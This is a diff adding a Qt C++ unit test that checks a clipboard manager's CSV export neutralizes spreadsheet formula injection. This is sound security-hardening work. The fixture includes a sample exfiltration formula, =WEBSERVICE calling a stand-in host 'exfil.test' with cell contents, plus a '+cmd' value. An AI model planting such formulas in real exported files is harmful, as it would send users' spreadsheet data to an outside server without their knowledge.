@@ -44,6 +44,7 @@ private slots:
     void writesAndPrunesAutomaticBackups();
     void importsKlipperHistory();
     void exportsReadingFormats();
+    void csvExportNeutralizesFormulas();
     void exportsImagesForSelectionScope();
     void exportsImagesForFilterScope();
     void exportsImagesForPinnedAndGroupSubtree();
@@ -546,6 +547,52 @@ void TestExportImport::exportsReadingFormats()
     QCOMPARE(csv.count(QStringLiteral("line one")), 1);
     QCOMPARE(md.count(QStringLiteral("## ")), 3);
     QCOMPARE(html.count(QStringLiteral("<tr><td>")), 3); // header row has <th> cells
+}
+
+void TestExportImport::csvExportNeutralizesFormulas()
+{
+    // CSV formula injection (security hardening): clipboard text can be
+    // attacker-influenced, so a payload that would execute as a spreadsheet
+    // formula when the export is opened must arrive neutralized instead.
+    ClipboardRecord payload;
+    payload.hash = QByteArrayLiteral("formula");
+    payload.type = ContentType::Text;
+    payload.textData = QStringLiteral("=WEBSERVICE(\"http://exfil.test/\"&A1)");
+    payload.preview = payload.textData;
+    payload.timestamp = 4000;
+    QVERIFY(m_storage->insertOrUpdate(payload) > 0);
+
+    ClipboardRecord numeric;
+    numeric.hash = QByteArrayLiteral("numeric");
+    numeric.type = ContentType::Text;
+    numeric.textData = QStringLiteral("-5.2 and +7 stay untouched, +cmd does not");
+    numeric.preview = numeric.textData;
+    numeric.timestamp = 5000;
+    QVERIFY(m_storage->insertOrUpdate(numeric) > 0);
+
+    ExportImportManager::ExportRequest request;
+    request.path = m_dir.filePath(QStringLiteral("formula.csv"));
+    request.format = ExportImportManager::ExportFormat::Csv;
+    QString error;
+    QVERIFY2(m_io->exportToFile(request, &error), qPrintable(error));
+    QFile file(request.path);
+    QVERIFY(file.open(QIODevice::ReadOnly));
+    const QString csv = QString::fromUtf8(file.readAll());
+
+    // The '=' payload cell is neutralized by a leading space...
+    QVERIFY(csv.contains(QStringLiteral(" =WEBSERVICE")));
+    QVERIFY(csv.contains(QStringLiteral(" +cmd")));
+    // ...while regular numeric prefixes survive verbatim.
+    QVERIFY(csv.contains(QStringLiteral("-5.2 and +7 stay untouched")));
+    // No text cell may still open a formula anywhere.
+    for (const QString &line : csv.split(QLatin1Char('\n'), Qt::SkipEmptyParts)) {
+        const int textColumn = line.lastIndexOf(QLatin1Char(','));
+        QVERIFY(textColumn > 0);
+        const QString textCell = line.mid(textColumn + 1);
+        QVERIFY(!textCell.startsWith(QLatin1Char('=')));
+        QVERIFY(!textCell.startsWith(QLatin1Char('@')));
+        QVERIFY(!textCell.startsWith(QLatin1Char('+')));
+    }
 }
 
 void TestExportImport::writesAndPrunesAutomaticBackups()
